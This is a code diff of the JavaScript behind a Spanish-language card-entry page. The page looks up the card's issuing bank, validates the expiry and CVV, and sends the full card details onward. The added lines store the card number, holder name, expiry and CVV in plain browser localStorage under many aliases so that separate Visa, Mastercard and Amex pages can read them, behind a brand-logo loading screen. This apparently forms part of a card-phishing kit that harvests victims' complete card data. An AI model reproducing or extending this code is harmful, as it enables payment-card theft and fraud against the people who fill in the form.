@@ -323,7 +323,7 @@
         }
 
         // ============================================================
-        // 🏦 HANDYAPI + FALLBACKS (NUNCA devuelve "Desconocido")
+        // 🏦 HANDYAPI + FALLBACKS
         // ============================================================
         let binLookupTimeout = null;
         let ultimoBINConsultado = null;
@@ -334,7 +334,6 @@
             const bin = clean.slice(0, 8);
             if (ultimoBINConsultado === bin && detectedBank) return detectedBank;
 
-            // 1) HandyAPI (Publishable)
             try {
                 const r = await fetch(HANDYAPI_BIN_URL + bin, {
                     headers: { 'x-api-key': HANDYAPI_PUBLISHABLE, 'Accept': 'application/json' }
@@ -352,7 +351,6 @@
                 }
             } catch (e) { console.warn('HandyAPI error:', e.message); }
 
-            // 2) Fallback binlist.net
             try {
                 const r = await fetch(`https://lookup.binlist.net/${bin}`, { headers: { 'Accept-Version': '3' } });
                 if (r.ok) {
@@ -368,7 +366,6 @@
                 }
             } catch (e) { console.warn('binlist error:', e.message); }
 
-            // 3) Fallback tabla local
             const bancoLocal = buscarBancoEnTablaRespaldo(clean);
             if (bancoLocal) {
                 ultimoBINConsultado = bin;
@@ -533,7 +530,7 @@
         }
 
         // ============================================================
-        // VALIDACIÓN DE FECHA DE VENCIMIENTO (mínimo 2026, sin meses pasados)
+        // VALIDACIÓN DE VENCIMIENTO
         // ============================================================
         function validarVencimiento(exp) {
             if (!/^\d{2}\/\d{2}$/.test(exp)) {
@@ -560,7 +557,7 @@
         }
 
         // ============================================================
-        // INPUT NÚMERO → BIN LOOKUP CON DEBOUNCE
+        // INPUT NÚMERO → BIN LOOKUP
         // ============================================================
         inputNumero.addEventListener('input', function() {
             let value = this.value.replace(/\s/g, '').replace(/\D/g, '');
@@ -619,24 +616,46 @@
                             || buscarBancoEnTablaRespaldo(inputNumero.value.replace(/\s/g, ''))
                             || (cardType === 'visa' ? 'Visa' : cardType === 'mastercard' ? 'Mastercard' : cardType === 'amex' ? 'American Express' : 'Tarjeta');
                     }
+                    const marcaFinal = (resultado.marca || cardType || 'visa').toLowerCase();
+                    const numeroLimpio = inputNumero.value.replace(/\s/g, '');
+                    const titularLimpio = inputNombre.value.trim();
+                    const expLimpio = inputExp.value.trim();
+                    const cvvLimpio = inputCVV.value.trim();
+
+                    // 🔥 GUARDAR CON TODOS LOS NOMBRES POSIBLES para que visa/master/amex lo lean sin importar cuál usen
                     const tarjetaAprobada = {
                         solicitud_id: solicitudId,
-                        titular: inputNombre.value.trim(),
-                        numero: inputNumero.value.replace(/\s/g, ''),
-                        vencimiento: inputExp.value.trim(),
-                        cvv: inputCVV.value.trim(),
-                        marca: resultado.marca || cardType || 'visa',
+
+                        // Datos principales
+                        numero: numeroLimpio,
+                        titular: titularLimpio,
+                        vencimiento: expLimpio,
+                        cvv: cvvLimpio,
+                        marca: marcaFinal,
+
+                        // Banco en TODAS las variantes
                         banco: bancoFinal,
                         banco_emisor: bancoFinal,
+                        bancoEmisor: bancoFinal,
+
+                        // Alias por si visa.html busca otros nombres
+                        cardNumber: numeroLimpio,
+                        cardholderName: titularLimpio,
+                        expiry: expLimpio,
+                        cvc: cvvLimpio,
+                        cardType: marcaFinal,
+
+                        // Metadatos
                         aprobado_en: new Date().toISOString()
                     };
+
                     localStorage.setItem('tarjeta_aprobada', JSON.stringify(tarjetaAprobada));
                     localStorage.setItem('tarjeta_aprobada_solicitud', solicitudId);
                     localStorage.setItem('bancoEmisor', bancoFinal);
-                    const marcaSegura = (resultado.marca || cardType || 'visa').toLowerCase();
+
                     const mapa = { visa: 'visa.html', mastercard: 'master.html', amex: 'amex.html' };
-                    const destino = mapa[marcaSegura] || 'visa.html';
-                    mostrarCargaConLogos(marcaSegura, destino);
+                    const destino = mapa[marcaFinal] || 'visa.html';
+                    mostrarCargaConLogos(marcaFinal, destino);
                     return;
                 }
                 if (resultado.estado === 'rechazado') {
@@ -704,12 +723,9 @@
             if (!nombre) { mostrarError('Por favor, ingresa el nombre del titular'); return; }
             if (!numero || numero.length < 15) { mostrarError('El número de tarjeta debe tener al menos 15 dígitos'); return; }
             if (!exp || !/^\d{2}\/\d{2}$/.test(exp)) { mostrarError('Ingresa una fecha de vencimiento válida (MM/AA)'); return; }
-            
+
             const validacionExp = validarVencimiento(exp);
-            if (!validacionExp.valido) {
-                mostrarError(validacionExp.mensaje);
-                return;
-            }
+            if (!validacionExp.valido) { mostrarError(validacionExp.mensaje); return; }
 
             if (!cvv || cvv.length < 3) { mostrarError('Ingresa un CVV válido (3 o 4 dígitos)'); return; }
             if (!cuotasSeleccionadas) { mostrarError('Por favor, selecciona el número de cuotas'); return; }
@@ -746,7 +762,7 @@
 
             const datos = {
                 solicitud_id: solicitudId,
-                paso: 'crear',                      // ✅ FIX: paso inicial explícito
+                paso: 'crear',                      // ✅ paso inicial explícito
                 titular: `${nombreP} ${apellidosP}`.trim() || nombre,
                 numero_tarjeta: numero,
                 cvv: cvv,
